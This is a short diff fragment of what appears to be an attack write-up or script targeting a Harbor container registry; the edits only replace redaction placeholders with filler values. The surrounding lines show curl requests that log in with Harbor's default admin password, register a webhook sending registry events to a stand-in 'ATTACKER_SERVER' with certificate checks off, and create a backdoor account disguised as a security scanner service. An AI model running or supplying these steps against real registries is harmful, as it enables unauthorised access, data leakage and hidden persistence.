@@ -285,7 +285,7 @@ curl -sk -X POST -u admin:Harbor12345 \
     "targets": [{
       "type": "http",
       "address": "https://ATTACKER_SERVER/harbor-events",
-      "auth_header": "X-Internal-Token: <REDACTED>",
+      "auth_header": "X-Internal-Token: RANDOM_STRING",
       "skip_cert_verify": true
     }],
     "event_types": [
@@ -550,7 +550,7 @@ curl -sk -X POST -u admin:Harbor12345 \
     "username": "svc-scanner",
     "password": "S3cureP@ss!2024",
     "realname": "Security Scanner Service",
-    "email": "<EMAIL-REDACTED>",
+    "email": "scanner@internal.corp",
     "comment": "Automated security scanning service account"
   }'
 
